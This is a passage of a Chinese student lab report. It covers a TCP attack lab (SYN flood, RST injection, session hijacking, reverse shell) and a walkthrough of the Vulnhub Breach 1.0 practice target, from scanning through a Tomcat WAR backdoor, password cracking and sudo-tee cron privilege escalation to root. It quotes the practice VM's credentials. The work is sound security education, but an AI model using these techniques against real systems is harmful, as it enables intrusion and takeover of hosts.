+<p>（2）md5collgen 工具的使用：md5collgen 工具正是利用了MD5算法的这些缺陷，通过精心设计的算法和计算过程，能够基于给定的前缀，生成两个不同的文件，使它们的MD5 哈希值相同。在实验中，我们先创建一个前缀文件（如prefix.txt），md5collgen会在这个前缀的基础上，通过调整后续的数据部分（碰撞数据），让最终生成的两个文件（如prefix1 和prefix2）具有相同的MD5值。</p>
+<p>（3）文件结构与恶意代码的嵌入：对于可执行文件，我们可以在不改变其MD5 哈希值的前提下，通过巧妙地组合和修改文件内容来实现不同的行为。</p>
+<p>（4）哈希算法的特性：哈希算法只关注最终计算得到的哈希值，而不关心输入数据的具体内容和结构。只要输入数据经过哈希计算后，得到的128 位哈希值相同，就认为是碰撞成功。因此，即使两个可执行文件在执行行为上有很大差异，只要它们经过MD5 计算后的哈希值一致，就满足了MD5 碰撞的条件。</p>
+<h3 id="md5-summary">3 实验总结</h3>
+<p>通过之前密码学的学习，我们知道一种安全的单向哈希函数需要满足两个特性：单向性和抗碰撞性。单向性确保给定哈希值h 时，在计算上难以找到输入M使得hash(M)=h；抗碰撞性则保证在计算上难以找到两个不同输入M1 和M2 使得hash(M1)=hash(M2)。虽然我们能理解单向性的重要性，但难以直观把握抗碰撞性的必要性以及这类攻击可能造成的实际影响。通过本次实验，我们理解了碰撞攻击的影响，并亲眼目睹当广泛使用的单向哈希函数丧失抗碰撞性时可能引发的破坏。</p>
+</section>
+<section id="lab-tcp"><h2>三、TCP 攻击实验</h2>
+<h3 id="tcp-task">1 作业题目</h3>
+<p>本实验的学习目标是让学生获得有关漏洞以及针对这些漏洞的攻击的第一手经验。聪明人从错误中学习。在安全教育中，我们研究导致软件漏洞的错误。研究过去的错误不仅有助于学生理解为什么系统容易受到攻击，为什么“看似良性”的错误会变成灾难，以及为什么需要许多安全机制。更重要的是，它还帮助学生了解漏洞的常见模式，从而避免将来犯类似的错误。此外，使用漏洞作为案例研究，学生可以学习安全设计、安全编程和安全测试的原则。</p>
+<p>TCP/IP 协议中的漏洞代表了协议设计和实现中的一种特殊类型的漏洞；它们提供了一个宝贵的教训，说明了为什么安全性应该从一开始就设计好，而不是事后才加上。此外，研究这些漏洞有助于学生了解网络安全的挑战以及为什么需要许多网络安全措施。在本实验中，学生将对TCP 进行几个攻击。本实验涵盖以下主题：</p>
+<p>TCP 协议TCP SYN 洪水攻击和SYN cookieTCP 重置攻击TCP 会话劫持攻击反向shell</p>
+<h3 id="tcp-steps">2 实验步骤及结果</h3>
+<p>实验准备：</p>
+<figure><img src="/assets/netsec/tcp-001.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/tcp-002.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>启动容器，其中有一台攻击者和三台主机。</p>
+<h4>Task1: SYN Flooding Attack</h4>
+<p>实验分析：SYN flood 是一种DoS 攻击形式，攻击者向受害者的TCP 端口发送许多SYN 请求，但无意完成3 路握手过程。攻击者要么使用欺骗的IP地址，要么不继续该过程。通过这种攻击，攻击者可以向受害者的队列灌水，该队列用于半开连接，即已完成SYN、SYN-ACK 但尚未得到最终ACK 的连接。</p>
+<p>当队列满时，受害者就无法再接受任何连接。</p>
+<figure><img src="/assets/netsec/tcp-003.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>我们可以通过命令查看系统设置的排队大小范围，可以看到上限为256。</p>
+<h4>Task1.1:Launching the Attack Using Python</h4>
+<p>任务内容：使用python 来实现SYN Flooding 攻击。</p>
+<p>（1）因为受害者的主机IP 为10.9.0.5，所以要修改synflood.py 如下：</p>
+<figure><img src="/assets/netsec/tcp-004.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）查看当前受害机的tcp 连接：</p>
+<figure><img src="/assets/netsec/tcp-005.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>（3）在攻击主机上运行synflood.py，并在受害主机上查看结果：</p>
+<figure><img src="/assets/netsec/tcp-006.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/tcp-007.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/tcp-008.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到此时的所有连接都是半连接状态。</p>
+<p>（4）此时我们尝试去连接该主机，发现只有一小会连接不上，并且之后的所有连接都是瞬时连接：</p>
+<figure><img src="/assets/netsec/tcp-009.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>第一次是因为python 程序跑的不够快，其他用户总有机会抢过它，而之后能立即连接是因为受害者主机记住了原来的连接。</p>
+<h4>Task1.2:Launch the Attack Using C</h4>
+<p>任务分析：使用C 语言实现SYN Flooding 攻击。</p>
+<p>（1）首先清除受害者主机的缓存：</p>
+<figure><img src="/assets/netsec/tcp-010.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）运行程序查看结果：</p>
+<figure><img src="/assets/netsec/tcp-011.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到受害者的连接全部处于半连接状态。</p>
+<p>（3）此时尝试连接受害者的主机：</p>
+<figure><img src="/assets/netsec/tcp-012.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到连接失败，这是因为这个C 语言程序运行的非常快，用户机在连接时抢不过该程序。</p>
+<h4>Task1.3:Enable the SYN Cookie Countermeasure</h4>
+<p>任务分析：启用SYN cookie 机制，并再次运行攻击，比较结果。</p>
+<p>（1）清空缓存并启用SYN Cookie:</p>
+<figure><img src="/assets/netsec/tcp-013.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）再次运行synflood,查看运行结果：</p>
+<figure><img src="/assets/netsec/tcp-014.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/tcp-015.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到队列已满，但是仍然可以连接。</p>
+<h4>Task2: TCP RST Attacks on telent Connections</h4>
+<p>实验分析：TCP RST 攻击可终止两个受害者之间已建立的TCP 连接。</p>
+<p>例如，如果两个用户A 和B 之间有一个已建立的telnet 连接（TCP），攻击者可以伪造一个从A 发送到B 的RST 数据包，从而破坏现有连接。要成功实施这种攻击，攻击者需要正确构建TCP RST 数据包。在此任务中，我们需要从虚拟机发起TCP RST 攻击，以破坏容器A 和B 之间现有的telnet 连接。为了简化实验，我们假设攻击者和受害者在同一个局域网中，即攻击者可以观察到A 和B 之间的TCP 流量。</p>
+<p>（1）在宿主机查看网桥的名称为br-c10d717ec6ab:</p>
+<figure><img src="/assets/netsec/tcp-016.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）按照信息编写tcprst.py：</p>
+<figure><img src="/assets/netsec/tcp-017.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>把iface 换成刚得到的网桥的名称，把host 设为10.9.0.5。</p>
+<p>（3）尝试连接10.9.0.5：</p>
+<figure><img src="/assets/netsec/tcp-018.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到尝试连接10.9.0.5 时显示被关闭，成功完成任务，通过伪造RST截断连接。</p>
+<h4>Task3: TCP Session Hijacking:</h4>
+<p>任务分析：TCP 会话劫持攻击的目的是通过向两个受害者之间的现有TCP 连接（会话）注入恶意内容来劫持该会话。如果该连接是telnet 会话，攻击者可将恶意命令（如删除重要文件）注入该会话，导致受害者执行恶意命令。在本任务中，需要演示如何劫持两台计算机之间的telnet 会话。我们的目标是让telnet 服务器运行来自我们的恶意命令。为简化任务，我们假设攻击者和受害者在同一局域网内。</p>
+<p>（1）编写并运行结合嗅探和伪造的自动化攻击程序tcphijacking.py 如下：</p>
+<figure><img src="/assets/netsec/tcp-019.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>按要求在框架代码下填入对应的内容。</p>
+<p>（2）执行程序，查看10.9.0.5 受害者主机的文件：</p>
+<figure><img src="/assets/netsec/tcp-020.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到受害机上被成功写入我们的文件，说明攻击成功。</p>
+<h4>Task4: Creating Reverse Shell using TCP Session Hijacking:</h4>
+<p>实验分析：当攻击者利用TCP 会话劫持向受害者机器注入命令时，他们并不希望在受害者机器上运行一个简单的命令，而是希望运行许多命令。显然，通过TCP 会话劫持来运行这些命令是不方便的。攻击者想要达到的目的是利用攻击设置后门，这样他们就可以利用这个后门方便地进行进一步破坏。设置后门的一种非典型方法是从受害者机器上运行一个反向shell，让攻击者通过shell访问受害者机器。反向shell 是在远程机器上运行的shell 进程，可连接回攻击者的机器。一旦远程机器被入侵，攻击者就可以方便地访问远程机器。</p>
+<p>（1）先编写reverseshell.py 代码如下：</p>
+<figure><img src="/assets/netsec/tcp-021.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）在attacker 主机上开启监听：</p>
+<figure><img src="/assets/netsec/tcp-022.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>（3）使用telnet 连接10.9.0.5 受害者主机，并在attacker 上运行reverseshell.py，可以看到运行结果：</p>
+<figure><img src="/assets/netsec/tcp-023.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/tcp-024.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/tcp-025.jpg" alt="TCP 攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到成功拿到了victim 的shell。</p>
+</section>
+<section id="lab-breach"><h2>四、Vulnhub 实战靶场 Breach 1.0</h2>
+<h3 id="breach-task">1 作业题目</h3>
+<p>1、以Vulnhub 实战靶场Breach1.0 攻击目标</p>
+<p>2、使用kali 为攻击环境（可选）</p>
+<p>3、实验步骤参考：https://www.cnblogs.com/sym945/p/13604758.html</p>
+<p>若有不清楚的地方可参考其他网络资源以及咨询老师。</p>
+<p>4、在学习通上写出实验过程、截图以及分析结果。</p>
+<h3 id="breach-steps">2 实验步骤及结果</h3>
+<h4>2.1 环境搭建：</h4>
+<p>（1）设置子网IP 为192.168.110.0，并在“DHCP 设置”中修改起始IP 和终止IP 的范围为192.168.110.128-192.168.110.254，并在配置后修改Breach1的网络适配器为“仅主机模式”，把kali 主机也配置为仅主机模式:</p>
+<figure><img src="/assets/netsec/breach-001.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-002.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2）查看一下自己kali 主机的IP：</p>
+<figure><img src="/assets/netsec/breach-003.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<h4>2.2 Web 信息收集:主机发现</h4>
+<p>使用nmap 来进行局域网的主机发现：</p>
+<figure><img src="/assets/netsec/breach-004.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>图中共有三个IP，因为192.168.110.1 是我们物理机的IP，而192.168.110.100 是我们kali 机器的IP，所以192.168.110.140 是靶机的IP，所以我们确定了渗透目标的地址：192.168.110.140。</p>
+<h4>2.3 Web 信息收集:端口扫描</h4>
+<p>确定目标后，我们使用nmap 查看目标的端口开放情况：</p>
+<figure><img src="/assets/netsec/breach-005.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，目标开放了一堆端口，因为一个服务对应一个端口，而这有这么多端口，所以我们推测应该是安装了安全设备，混淆我们的视听。</p>
+<h4>2.4 Web 信息收集：页面信息收集</h4>
+<p>（1）先从最熟悉的http 80 端口开始渗透，访问目标的80 端口：</p>
+<figure><img src="/assets/netsec/breach-006.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，这是一个小故事，而这个入侵排查小组的领导人的名字是Bill Lumbergh</p>
+<p>（2）查看页面源代码：</p>
+<figure><img src="/assets/netsec/breach-007.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，网页源代码中有一串字符，我们可以判断出来这是base64 加密。</p>
+<p>（3）进行base64 解密：</p>
+<figure><img src="/assets/netsec/breach-008.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-009.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，进行两次解密，能够解密出来一个Key：Value 格式的字符串。</p>
+<h4>2.5 Web 信息收集：Employee portal:</h4>
+<p>（1）因为鼠标移动到上面那个图中的人像位置上时，鼠标会变成小手，说明这是一个超链接，点击超链接，来到导航页面：</p>
+<figure><img src="/assets/netsec/breach-010.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2）可以看到导航页面上有一个“Employee portal”即员工门户的界面，我们进入看看：</p>
+<figure><img src="/assets/netsec/breach-011.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，这是一个impresscms 框架，并且页面上有一个登录框。</p>
+<p>（3）我们之前通过base64 破解得到的有一个Key:Value 格式的值，我们进行尝试能不能成功登陆：</p>
+<figure><img src="/assets/netsec/breach-012.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-013.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，通过上面解密得到的账号密码，我们成功进入到了员工门户。</p>
+<h4>2.6 impresscms 信息收集：获取keystore 文件：</h4>
+<p>（1）我们可以看到inbox 比较醒目，我们先查看其中的信息：</p>
+<figure><img src="/assets/netsec/breach-014.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2）先看第一个信息，“Posting sensitive content”,虽然没有什么信息，但我们可以确定查看的是谁的信息：</p>
+<figure><img src="/assets/netsec/breach-015.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（3）继续看第二个信息，“IDS/IPS system”,这其实是两个安全设备：</p>
+<figure><img src="/assets/netsec/breach-016.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（4）继续看第三个信息，“FWD:Thank you for your purchase of Super Sercret Cert Pro!”:</p>
+<figure><img src="/assets/netsec/breach-017.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>我们通过这个信息可以得知，我们似乎可以得到一个SSL 证书，而SSL一般是与HTTPS 配合使用的</p>
+<p>（5）我们访问这个IP 地址，可以下载一个.keystore 文件：</p>
+<figure><img src="/assets/netsec/breach-018.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<h4>2.7 impresscms 信息收集：获取攻击流量包</h4>
+<p>（1）继续对impresscms 后台进行信息收集，把全部的都点一遍，最后我们会在“view account”菜单下发现以下内容：</p>
+<figure><img src="/assets/netsec/breach-019.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2）点击进入”SSL implementation test capture”:</p>
+<figure><img src="/assets/netsec/breach-020.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>我们可以从中得到一些信息，它们红队重现了Hack 攻击，并且上传了一份pcap 流量包，地址如下：</p>
+<p>http://192.168.110.140/impresscms/_SSL_test_phase1.pcap；pcap 流量包中的流量被加密了，Peter Gibbons 无法对其解密；有人告诉Peter Gibbons, alias，storepassword 和keypassword，都叫tomcat。</p>
+<p>（3）那我们首先把pcap 流量包下载下来：</p>
+<figure><img src="/assets/netsec/breach-021.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<h4>2.8 流量包数据分析：TLSv1.2</h4>
+<p>pcap 是一个流量包，我们需要借助wireshark 进行分析，使用wireshark加载刚刚下载下来的流量包：</p>
+<figure><img src="/assets/netsec/breach-022.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-023.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>流量包中有UDP,TCP,TLSv1.2 协议的内容，其中，TLS v1.2 实际上是从SSL 发展而来，所以我们捕获的流量包中的TLSv1.2 协议的流量就是被加密的流量，既然有加密，就肯定能解密，解密需要用到一组密钥。</p>
+<h4>2.9 流量包数据分析：keystore 导出SSL 证书：</h4>
+<p>（1）我们之前得到过一个breach.keystore 文件，通过下面的命令可以列出密钥库中的条目内容，列出密钥库条目是需要密码的，但从前面的信息收集中我们已经得知密码是tomcat。</p>
+<figure><img src="/assets/netsec/breach-024.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-025.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-026.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<h4>2.10 流量包数据分析：wireshark 解密https 流量：</h4>
+<p>有了SSL 的私钥证书，我们可以使用wireshark 对TLSv1.2 协议流量进行解密，将上面得到的SSL 私钥证书导入进去：</p>
+<figure><img src="/assets/netsec/breach-027.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-028.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，检测出了一堆的http 请求。</p>
+<h4>2.11 流量包数据分析：http 攻击链路还原：</h4>
+<p>（1）筛选出流量中的http 协议，然后进行追踪一下，可以看到以下内容：</p>
+<figure><img src="/assets/netsec/breach-029.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2）我们可以看到攻击者登陆了一个后台，我们把200 的那个http 请求响应的HTML 代码下载下来看看：</p>
+<figure><img src="/assets/netsec/breach-030.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-031.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>如上，我们可以看到，下载下来的html 的内容明显就是一个tomcat 的后台页面。</p>
+<p>（3）然后进入请求服务端的tomcat 的后台页面查看：</p>
+<figure><img src="/assets/netsec/breach-032.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，我们可以看到请求IP+端口+路径，以及协议我们都知道了，直接发起请求。</p>
+<h4>2.12 攻击链还原：访问目标tomcat 后台：</h4>
+<p>（1）如果使用自带的浏览器，无法访问这个网站：</p>
+<figure><img src="/assets/netsec/breach-033.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2）我们使用burpsuite 内置的浏览器进行访问，因为BP 浏览器中间隔了一个BP，BP 将会以服务端发送过来的数据，用自己的证书签名后发送给客户的浏览器：</p>
+<figure><img src="/assets/netsec/breach-034.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，成功得到了一个认证窗口。</p>
+<h4>2.13 数据包流量分析：HTTP Basic 认证：</h4>
+<p>（1）查找账户密码：</p>
+<figure><img src="/assets/netsec/breach-035.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-036.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，在请求的请求包中，我们成功找到了Authorization 认证字段，并且得到了明文的账号密码，账号：tomcat；密码：</p>
+<p>Tt\5D8F(#!*u=G)4m7zB。</p>
+<p>（2）使用得到的账号密码进行登录：</p>
+<figure><img src="/assets/netsec/breach-037.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，成功进入了靶机的Tomcat 后台，而Tomcat 后台一般是用来部署项目。</p>
+<h4>2.14 Tomcat 后台渗透：</h4>
+<p>（1）先使用命令通过该系统生成一个war 的后门文件：</p>
+<figure><img src="/assets/netsec/breach-038.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-039.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2）然后输入命令开启shell 的接收端：</p>
+<figure><img src="/assets/netsec/breach-040.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（3）然后把上面获得的war 后门部署到tomcat 上并访问即可：</p>
+<figure><img src="/assets/netsec/breach-041.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-042.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（4）然后访问部署的后门项目，服务器端解析了后门代码，把控制权移交给了kali 攻击机：</p>
+<figure><img src="/assets/netsec/breach-043.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-044.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，成功拿到了靶机的shell 了。</p>
+<h4>2.15 Linux 主机渗透：半交互shell=&gt;交互式shell：</h4>
+<p>（1）先查看当前是什么权限：</p>
+<figure><img src="/assets/netsec/breach-045.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2)使用python 命令进行对shell 进行美化一下：</p>
+<figure><img src="/assets/netsec/breach-046.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<h4>2.16 Linux 主机渗透：主机用户信息收集</h4>
+<p>（1）先查看内核版本：</p>
+<figure><img src="/assets/netsec/breach-047.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2）我们先查看</p>
+<figure><img src="/assets/netsec/breach-048.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>我们分析一下上面得到的结果，当前系统中有几个可疑的账号，比如root,milton,blumbergh。</p>
+<h4>2.17 Linux Web 用户渗透：tomcat web 目录信息挖掘：</h4>
+<p>因为目前我们的用户是tomcat6，这是一个管理web 服务的用户，所以有权限访问Web 目录，在写php 或者搭建过服务器的过程中，我们会经常把数据库的一个密码写入到一个文件中，然后在项目中需要与数据库建立连接的地方再引用该文件，所以我们去web 目录下进行查看：</p>
+<figure><img src="/assets/netsec/breach-049.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-050.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>我们可以看到几个比较奇怪的文件，我们可以看看第一个文件，可以看到当前服务器中安装了数据库，且数据库中的账号为root，密码为空，而当前站点使用的是impresscms。</p>
+<h4>2.18 数据库信息挖掘：数据库系统用户密码获取：</h4>
+<p>（1）因为靶机上有mysql，我们使用命令尝试连接一下数据库：</p>
+<figure><img src="/assets/netsec/breach-051.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，我们可以直接进入靶机的数据库中。</p>
+<p>（3）我们可以使命令查看数据库名称：</p>
+<figure><img src="/assets/netsec/breach-052.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（4）我们可以设置当前使用的数据库，比如mysql 数据库，然后再查看这个库中的表：</p>
+<figure><img src="/assets/netsec/breach-053.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（5）可以看到数据库中有一个user 表，我们可以查看一下表结构，不过我们只关注用户的账号和密码：</p>
+<figure><img src="/assets/netsec/breach-054.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-055.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，密码是通过md5 加密的，而我们可以看到，上面的一个用户名为milton，这是/etc/passwd 中的一个用户。</p>
+<p>（6）进行密码爆破：</p>
+<figure><img src="/assets/netsec/breach-056.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，破解出来的明文是thelaststraw。</p>
+<h4>2.19 Linux 权限提升：数据库弱口令：</h4>
+<p>在上一个阶段中，我们通过一个在线网站，成功破解了对方数据库中milton 用户的密码，而我们在之前渗透的Linux 系统中，就有这个用户，所以我们可以尝试一下：</p>
+<figure><img src="/assets/netsec/breach-057.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，我们成功从tomcat6 用户切换到了系统用户milton，密码就是刚刚从数据库中破译的密码。</p>
+<h4>2.20 Linux 主机用户渗透：历史命令挖掘：</h4>
+<p>一开始我们获得的shell 是tomcat6 的，这是一个管理web 应用的账户，没有home 目录，所以没有history 也很正常，而现在我们渗透的用户是主机系统中真实存在的用户，是有home 目录的，也会有history，所以我们先查看这个目录：</p>
+<figure><img src="/assets/netsec/breach-058.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，上面的两个su 证明了该用户是有root 和blumergh 的账号密码的。</p>
+<h4>2.21 Linux 主机用户渗透：主机目录信息收集：</h4>
+<p>我们进入milton 用户的主目录，再查看一下sh 文件中的内容：</p>
+<figure><img src="/assets/netsec/breach-059.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，没有得到任何有用的信息。</p>
+<h4>2.22 图片隐写豪取Bill Lumbergh 用户权限：</h4>
+<p>（1）我们对靶机进行目录扫描，可以发现以下这个路径：</p>
+<figure><img src="/assets/netsec/breach-060.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2）我们进行访问上面的这个路径：</p>
+<figure><img src="/assets/netsec/breach-061.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，文件夹中有一个图片正好叫bill.jpg，我们将这个图片下载下来，</p>
+<p>（3）我们可以使用exifool 命令进行提取出Bill Lumbergh 的账号密码：</p>
+<figure><img src="/assets/netsec/breach-062.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以得到，Bill Lumbergh 的账号密码就是coffeestains。</p>
+<p>（4）我们已经得到了密码，所以我们可以切换到blumbergh 账号：</p>
+<figure><img src="/assets/netsec/breach-063.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<h4>2.23 Linux 主机用户渗透：历史命令挖掘：</h4>
+<p>（1）我们已经得到了Bill Lumbergh 账户的控制权，我们看一看它的历史命令：</p>
+<figure><img src="/assets/netsec/breach-064.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>我们可以看到,Bill Lumbergh 看了一下/usr/share/cleanup 下的tidyup.sh文件。</p>
+<p>（2）所以我们查看一下这个目录：</p>
+<figure><img src="/assets/netsec/breach-065.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，这是一个Hacker 防御脚本，它每分钟运行一次，会把Hacker的恶意程序给删除掉。</p>
+<h4>2.24 Linux 信息收集：定时任务信息：</h4>
+<p>（1）接下来我们来查看一下系统中已经有的定时任务：</p>
+<figure><img src="/assets/netsec/breach-066.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>我们没有找到关于tidyup.sh 的定时任务。</p>
+<p>（2）我们查看一个tidyup.sh 的归属：</p>
+<figure><img src="/assets/netsec/breach-067.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，我们对其只拥有可读可执行的权限，不可编辑。</p>
+<h4>2.25 Linux 权限提升：sudo+定时任提权</h4>
+<p>（1）首先我们查看一下当前的用户可以使用sudo 执行的命令：</p>
+<figure><img src="/assets/netsec/breach-068.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，我们当前的用户即blumbergh 可以无密码的以root 身份运行sudo /usr/bin/tee /usr/share/cleanup/tidyup.sh 这个命令。</p>
+<h4>2.26 进行shell 反弹：</h4>
+<p>（1）我们使用nc 反弹shell，我们把反弹shell 的脚本写到shell.sh 中：</p>
+<figure><img src="/assets/netsec/breach-069.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/breach-070.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>（2）进行监听，等待靶机执行任务：</p>
+<figure><img src="/assets/netsec/breach-071.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，成功连接到了靶机，并且当前的权限是root，并使用python进行一下页面的美化。</p>
+<h4>2.27 夺取渗透目标：flag.txt：</h4>
+<p>我们查看所有包括被隐藏的文件，成功找到.flag.txt 文件：</p>
